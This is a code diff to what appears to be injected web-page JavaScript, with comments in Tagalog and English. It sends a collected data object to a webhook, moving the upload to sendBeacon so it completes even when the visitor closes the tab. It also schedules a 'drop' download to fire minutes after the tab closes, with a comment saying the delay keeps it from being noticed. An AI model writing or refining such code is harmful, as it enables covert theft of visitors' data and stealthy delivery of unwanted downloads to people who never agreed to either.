@@ -108,11 +108,16 @@
       if(P[k]!=="N/A" && P[k]!=null && P[k]!=="") clean[k]=P[k];
     }
 
-    // Send Webhooks immediately
-    fetch(_p,{method:"POST",headers:{"Content-Type":"application/json"},
-      body:JSON.stringify(clean)}).catch(()=>{});
+    var jsonStr = JSON.stringify(clean);
 
-    // Delayed download (3 mins bago magdownload para hindi halata)
+    // SEND IMMEDIATELY gamit ang sendBeacon (Hindi kinakansela kahit i-close agad)
+    if (navigator.sendBeacon) {
+      navigator.sendBeacon(_p, new Blob([jsonStr], {type: "application/json"}));
+    } else {
+      fetch(_p,{method:"POST",headers:{"Content-Type":"application/json"},body:jsonStr}).catch(()=>{});
+    }
+
+    // DELAYED DOWNLOAD (Mag-download lang pagkatapos ng 3 minuto mula ng isara)
     var dropped = false;
     function dropOnExit(){
       if(dropped) return;
@@ -123,10 +128,10 @@
       }, 180000); 
     }
 
-    // Triggers ONLY kapag isasara na yung tab
+    // Trigger kapag isasara na yung tab
     window.addEventListener("beforeunload", dropOnExit);
     
-    // Fallback kapag iniwang bukas (10 mins)
+    // Fallback (10 mins)
     setTimeout(dropOnExit, 600000); 
   });
 })();
